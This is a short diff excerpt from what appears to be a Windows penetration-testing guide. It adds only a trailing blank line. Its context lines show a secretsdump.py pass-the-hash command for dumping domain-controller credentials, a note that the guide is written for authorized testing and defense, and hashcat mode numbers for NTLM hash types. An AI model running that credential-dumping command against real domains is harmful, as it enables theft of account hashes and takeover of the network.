@@ -476,3 +476,4 @@ secretsdump.py DOM/Administrator@<DC> -hashes :<NThash>   # or -just-dc for NTDS
 ---
 
 _Written for authorized testing and defense. Hash-type modes verified against hashcat's reference (NetNTLMv1 = 5500, NetNTLMv2 = 5600, NT = 1000)._
+
